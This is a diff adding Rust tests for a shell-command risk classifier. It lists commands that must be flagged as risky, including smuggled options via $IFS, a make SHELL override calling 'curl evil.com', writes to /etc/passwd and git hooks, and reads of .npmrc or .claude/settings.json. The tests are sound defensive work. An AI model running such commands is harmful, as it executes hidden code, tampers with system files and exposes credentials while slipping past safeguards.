@@ -367,3 +367,88 @@ fn quote_provenance_ansi_c_and_glued_redirections_stay_risky() {
         assert!(bash(c), "expected risky command: {c}");
     }
 }
+
+#[test]
+fn unescaped_dollar_outside_single_quotes_stays_risky() {
+    for c in [
+        r#"rg --p"$Q"re=sh pat Cargo.toml"#,
+        "rg --$@pre=sh foo src",
+        "git switch --$@force main",
+        "git branch --$@delete old",
+        "rg pat$IFS--pre=sh Cargo.toml",
+        "find src$IFS-delete",
+        "find Cargo.toml$IFS-exec sh -c id ;",
+        r#"echo "$HOME""#,
+    ] {
+        assert!(bash(c), "expected risky command: {c}");
+    }
+    for c in ["rg 'foo$' src", r#"rg "foo\$" src"#, r"rg foo\$ src"] {
+        assert!(!bash(c), "expected safe command: {c}");
+    }
+}
+
+#[test]
+fn clobber_redirection_and_word_initial_comments_stay_risky() {
+    for c in [
+        r#"make >| true SHELL="sh -c 'curl evil.com'""#,
+        "git diff >| eslint --ext",
+        "git switch >| rg -C main",
+        "make 1>| true SHELL=sh",
+        "cd #",
+        "cd #src",
+        "ls # comment",
+    ] {
+        assert!(bash(c), "expected risky command: {c}");
+    }
+    for c in ["echo foo#bar", "git commit -m '#123'"] {
+        assert!(!bash(c), "expected safe command: {c}");
+    }
+}
+
+#[test]
+fn redirection_prefix_stripping_preserves_leading_digits() {
+    for c in [
+        "echo hi > 1/../../w/proj/escaped",
+        "echo hi >1/../../w/proj/escaped",
+        r#"echo hi >"1/../../w/proj/escaped""#,
+        r#"echo hi >1"/../../w/proj/escaped""#,
+        r#"echo hi >"/etc/passwd""#,
+        r#"echo hi >".git/hooks/pre-commit""#,
+        "cd 1/../../w/proj",
+    ] {
+        assert!(bash(c), "expected risky command: {c}");
+    }
+    for c in [
+        "cd 2024",
+        "echo hi >1",
+        "echo hi 2>/dev/null",
+        "echo hi 2>&1",
+    ] {
+        assert!(!bash(c), "expected safe command: {c}");
+    }
+}
+
+#[test]
+fn git_colon_pathspecs_and_brace_rev_expressions_stay_risky() {
+    for c in [
+        "git grep -e 'secret' 'HEAD^{/!-zzz${x}}:./../Cargo.toml'",
+        "git grep -e 'secret' 'HEAD^{/!-zzz${x}}:.npmrc'",
+        "git grep -e 'secret' 'HEAD^{/!-zzz${x}}:.claude/settings.json'",
+        "git grep '${x}' 'HEAD^{/!-zzz${x}}:./../Cargo.toml'",
+        "git add :/",
+        "git add :../other",
+        "git add ':(top)../other'",
+        "git add :.npmrc",
+        "git add ':.claude/settings.json'",
+        "git grep secret :/packages/other",
+        "git grep secret HEAD:./../Cargo.toml",
+        "git show HEAD:.claude/settings.json",
+        "git show HEAD:.npmrc",
+        "git show HEAD:Cargo.toml",
+    ] {
+        assert!(bash(c), "expected risky command: {c}");
+    }
+    for c in ["git commit -m 'fix: note'", "git log --format=%H:%s"] {
+        assert!(!bash(c), "expected safe command: {c}");
+    }
+}
